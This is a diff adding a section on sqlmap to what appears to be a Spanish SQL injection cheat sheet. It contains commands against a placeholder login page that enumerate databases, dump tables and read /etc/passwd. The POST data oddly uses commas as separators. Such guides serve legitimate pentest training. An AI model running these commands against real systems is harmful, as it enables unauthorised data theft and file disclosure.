@@ -322,3 +322,65 @@ SELECT FROM_BASE64('base64_data');
 ```
 
 ---
+
+### 7. Automatización con sqlmap
+
+[sqlmap](https://github.com/sqlmapproject/sqlmap) automatiza la detección y explotación de inyecciones SQL. Documentación de uso: [wiki de sqlmap](https://github.com/sqlmapproject/sqlmap/wiki/Usage).
+
+#### Comando base
+
+```bash
+sqlmap -u "http://TARGET/login.php" \
+  --data "username=a,password=a" --random-agent --level 3 --risk 2 --batch
+```
+
+#### Flags del comando base
+
+| Flag | Descripción |
+| ---- | ----------- |
+| `-u` | URL objetivo (aquí `http://TARGET/login.php`). |
+| `--data` | Cuerpo de la petición POST: indica a sqlmap qué parámetros testear (`username` y `password`). |
+| `--random-agent` | Usa un header `User-Agent` aleatorio y realista en cada petición. |
+| `--level 3` | Aumenta el número y la profundidad de las pruebas (por defecto `1`), incluyendo headers y cookies. |
+| `--risk 2` | Habilita payloads más agresivos (y potencialmente disruptivos) (por defecto `1`). |
+| `--batch` | Ejecución no interactiva: acepta automáticamente la respuesta por defecto a cada pregunta. |
+
+#### Flags de enumeración y extracción
+
+Los comandos de seguimiento reutilizan el comando base y añaden:
+
+| Flag | Descripción |
+| ---- | ----------- |
+| `--dbs` | Enumera las bases de datos disponibles. |
+| `-D NOMBRE_DB` | Selecciona una base de datos concreta. |
+| `--tables` | Enumera las tablas de la base de datos seleccionada. |
+| `-T NOMBRE_TABLA` | Selecciona una tabla concreta. |
+| `--dump` | Vuelca el contenido de la tabla seleccionada. |
+| `--file-read` | Lee un archivo del sistema de ficheros del objetivo (ej. `/etc/passwd`). |
+
+#### Flujo típico de explotación
+
+```bash
+# 1. Enumerar bases de datos
+sqlmap -u "http://TARGET/login.php" \
+  --data "username=a,password=a" --random-agent --level 3 --risk 2 --batch --dbs
+
+# 2. Enumerar tablas de una base de datos
+sqlmap -u "http://TARGET/login.php" \
+  --data "username=a,password=a" --random-agent --level 3 --risk 2 --batch \
+  -D NOMBRE_DB --tables
+
+# 3. Volcar una tabla
+sqlmap -u "http://TARGET/login.php" \
+  --data "username=a,password=a" --random-agent --level 3 --risk 2 --batch \
+  -D NOMBRE_DB -T NOMBRE_TABLA --dump
+
+# 4. Leer un archivo del sistema
+sqlmap -u "http://TARGET/login.php" \
+  --data "username=a,password=a" --random-agent --level 3 --risk 2 --batch \
+  --file-read /etc/passwd
+```
+
+Los archivos descargados (dumps y archivos leídos) se guardan por defecto en `~/.local/share/sqlmap/output/<host>/`.
+
+---
